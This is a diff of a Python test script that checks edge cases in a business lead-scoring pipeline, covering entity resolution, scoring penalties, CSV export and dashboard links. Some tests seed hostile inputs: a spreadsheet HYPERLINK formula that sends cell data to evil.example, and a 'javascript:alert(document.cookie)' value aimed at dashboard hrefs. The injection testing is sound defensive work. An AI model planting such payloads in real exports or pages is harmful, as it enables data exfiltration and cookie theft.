@@ -33,20 +33,24 @@ b=resolve(con,"MIDWEST EXPRESS INC",state="IL",ids={"usdot":"222"})
 print("same entity:", a==b, con.execute("select ids_json from entities where id=?",(a,)).fetchone()[0],
       "lookup 111 ->", con.execute("select count(*) from entities where json_extract(ids_json,'$.usdot')='111'").fetchone()[0])
 
-print("== SE-3 flag from a zero-point (group-suppressed) signal still penalises")
+print("== SE-3 flag from a zero-point (group-suppressed) signal still penalises (inline need config; independent of scoring.json edits)")
 con=fresh('c')
+need={"half_life_days":45,"lookback_days":180,"repeat_factor":0.5,"corroboration_bonus":10,"contactable_bonus":0,"flag_penalties":{"startup":12},
+      "rules":[{"id":"strong","signal_type":"new_motor_carrier","base":60,"group":"g"},
+               {"id":"weak_startup","signal_type":"authority_pending","base":20,"flag":"startup","group":"g"}]}
 e=resolve(con,"Acme Paving LLC",state="WI",ids={"usdot":"9"})
 t=date.today().isoformat()
-add_signal(con,entity_id=e,record_id=1,source_id="fmcsa_census",signal_type="new_motor_carrier",signal_date=t,amount=10,title="New USDOT 9: PRIVATE PROPERTY, 10 power unit(s)",source_url="u1")
-s1,p1,_=score_entity(con,con.execute("select * from entities where id=?",(e,)).fetchone(),"equipment_finance",scoring["needs"]["equipment_finance"])
-add_signal(con,entity_id=e,record_id=2,source_id="fmcsa_census",signal_type="authority_pending",signal_date=t,amount=10,title="authority pending",source_url="u2")
-s2,p2,f2=score_entity(con,con.execute("select * from entities where id=?",(e,)).fetchone(),"equipment_finance",scoring["needs"]["equipment_finance"])
-print("private fleet only:",s1,"| + suppressed authority_pending:",s2,f2,[(p['rule'] if 'rule' in p else p['type'],p['points']) for p in p2])
+add_signal(con,entity_id=e,record_id=1,source_id="fmcsa_census",signal_type="new_motor_carrier",signal_date=t,amount=10,title="new",source_url="u1")
+ent=lambda: con.execute("select * from entities where id=?",(e,)).fetchone()
+s1,_,_=score_entity(con,ent(),"x",need)
+add_signal(con,entity_id=e,record_id=2,source_id="fmcsa_census",signal_type="authority_pending",signal_date=t,amount=10,title="pending",source_url="u2")
+s2,p2,f2=score_entity(con,ent(),"x",need)
+print("strong only:",s1,"| + suppressed weak signal:",s2,f2,[(p.get('rule',p['type']),p['points']) for p in p2])
 
 print("== SE-4 CSV formula injection")
 con=fresh('d')
-e=resolve(con,'=HYPERLINK("http://evil.example/?x="&A1,"Click")',state="IL",ids={"chicago_account":"1"})
-add_signal(con,entity_id=e,record_id=1,source_id="chi_business_licenses",signal_type="business_license",signal_date=t,category="food_service",title="@SUM(1+1)",source_url="https://x")
+e=resolve(con,'=HYPERLINK("http://evil.example/?x="&A1,"Click")',state="IL",ids={"uei":"1"})
+add_signal(con,entity_id=e,record_id=1,source_id="usaspending_awards",signal_type="federal_contract_award",signal_date=t,amount=500000,category="construction",title="@SUM(1+1)",details={"naics":"236220","psc":"Z2AA"},source_url="https://x")
 score_all(con,scoring,["equipment_finance"])
 p=reports.export(reports.query_leads(con),os.path.join(td,'x.csv'))
 r=next(csv.DictReader(open(p))); print({k:r[k] for k in ('display_name','top_signal','reasons')})
@@ -55,8 +59,8 @@ print("== SE-5 dashboard: space-split evidence URL -> javascript: href")
 con=fresh('e')
 row={"id":"7 javascript:alert(document.cookie)","date_issued":t+"T00:00:00","legal_name":"Evil Diner LLC","state":"IL","license_description":"Retail Food Establishment","application_type":"ISSUE"}
 socrata.run(con, src('chi_business_licenses'), date(2026,11,1), date.today(), fetch=once([row]))
-score_all(con,scoring,["equipment_finance"])
-rows=reports.query_leads(con); print("evidence_urls:",repr(rows[0]['evidence_urls']))
+score_all(con,scoring,["commercial_insurance"])
+rows=reports.query_leads(con,need="commercial_insurance"); print("evidence_urls:",repr(rows[0]['evidence_urls']))
 print("hrefs the dashboard JS will emit:", rows[0]['evidence_urls'].split(' '))
 
 print("== SE-6 schema change: USAspending key renamed -> silent 0, status ok")
